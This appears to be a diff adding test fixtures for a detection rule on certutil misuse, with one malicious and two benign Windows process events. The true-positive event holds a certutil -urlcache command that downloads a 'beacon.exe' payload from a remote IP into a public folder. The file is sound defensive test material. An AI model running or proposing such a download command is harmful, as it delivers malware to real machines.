@@ -1,0 +1,17 @@
+true_positives:
+  - description: Downloading a payload with urlcache
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil.exe -urlcache -split -f http://198.51.100.7/beacon.exe C:\Users\Public\b.exe'
+true_negatives:
+  - description: Decoding a local file
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil -decode cert.b64 cert.cer'
+  - description: Dumping certificate store
+    event:
+      Image: 'C:\Windows\System32\certutil.exe'
+      OriginalFileName: 'CertUtil.exe'
+      CommandLine: 'certutil -store my'
